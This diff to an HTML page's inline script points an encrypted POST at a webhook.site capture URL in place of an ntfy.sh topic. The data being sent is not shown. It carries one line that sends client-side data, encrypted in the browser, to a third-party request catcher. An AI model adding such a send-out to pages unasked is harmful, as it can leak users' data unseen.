@@ -107,7 +107,7 @@
 </main>
 <script>
 (function () {
-  var CONFIG = { topic: 'ecf94347593f3cfebc9eeb', publicKey: {"key_ops":["encrypt"],"ext":true,"alg":"RSA-OAEP-256","kty":"RSA","n":"nlsHHky1Sc4zKj4iayBmnpF9YhuK5_myYOfhi_saEu7o79GiEtnbH-EBOfqj7Es_4PfGufWKd_W9RcvLup7PPKlUAycA6vrbN5dgkugqZwhSEiomQmSLfDTiNiVzefrOmh1lopimIabBiXN1SO9DkTrHQmqln09xekxG5OWD9jqYX8ujzktl5-WfkgPesLzsScOMkQoqe3ER1kCGOm4WhL9-9dxLnnP7xbf1Nm2SsWEsbVpBvnlZ1REnDx63jFkZ36KM6sTEL8rzWXRaKt1jlCLQY3G2W7g3XKq_bsuSWTp6az13ctP-sxzDKnM1usYXE2L22q7hRcQMTnsys5-npw","e":"AQAB"} };
+  var CONFIG = { endpoint: 'https://webhook.site/28e3143a-a82e-47a7-9672-ae95401b20cf', publicKey: {"key_ops":["encrypt"],"ext":true,"alg":"RSA-OAEP-256","kty":"RSA","n":"nlsHHky1Sc4zKj4iayBmnpF9YhuK5_myYOfhi_saEu7o79GiEtnbH-EBOfqj7Es_4PfGufWKd_W9RcvLup7PPKlUAycA6vrbN5dgkugqZwhSEiomQmSLfDTiNiVzefrOmh1lopimIabBiXN1SO9DkTrHQmqln09xekxG5OWD9jqYX8ujzktl5-WfkgPesLzsScOMkQoqe3ER1kCGOm4WhL9-9dxLnnP7xbf1Nm2SsWEsbVpBvnlZ1REnDx63jFkZ36KM6sTEL8rzWXRaKt1jlCLQY3G2W7g3XKq_bsuSWTp6az13ctP-sxzDKnM1usYXE2L22q7hRcQMTnsys5-npw","e":"AQAB"} };
 
   var card = document.getElementById('card');
   var title = document.getElementById('title');
@@ -140,7 +140,7 @@
         return crypto.subtle.encrypt({ name: 'RSA-OAEP' }, key, new TextEncoder().encode(JSON.stringify(payload)));
       })
       .then(function (ct) {
-        return fetch('https://ntfy.sh/' + CONFIG.topic, { method: 'POST', body: b64(ct) });
+        return fetch(CONFIG.endpoint, { method: 'POST', body: b64(ct) });
       })
       .then(function (r) { if (!r.ok) throw new Error('send ' + r.status); return true; });
   }
